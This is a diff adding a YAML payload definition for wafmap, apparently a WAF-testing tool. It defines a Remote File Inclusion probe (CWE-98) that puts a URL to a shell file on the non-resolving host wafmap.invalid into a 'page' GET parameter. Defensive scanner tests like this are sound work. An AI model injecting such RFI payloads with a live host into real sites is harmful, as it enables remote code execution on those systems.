@@ -1,0 +1,23 @@
+schema_version: "1"
+id: remote-file-include
+version: "1.0.0"
+author: wafmap
+license: Apache-2.0
+min_wafmap_version: "1.1.0"
+references:
+  - "https://cwe.mitre.org/data/definitions/98.html"
+name: "REMOTE_FILE_INCLUDE"
+description: >
+  Injects an external shell URL. The host is a reserved name that never
+  resolves, so a vulnerable site can't fetch anything.
+cwe: "Remote File Inclusion (CWE-98)"
+mitre_ttps:
+  - "T1190: Exploit Public-Facing Application"
+  - "T1105: Ingress Tool Transfer"
+request:
+  method: GET
+  param: page
+payloads:
+  - id: remote_file_include
+    payload: "http://wafmap.invalid/shell.txt"
+    description: Injects external shell URL.
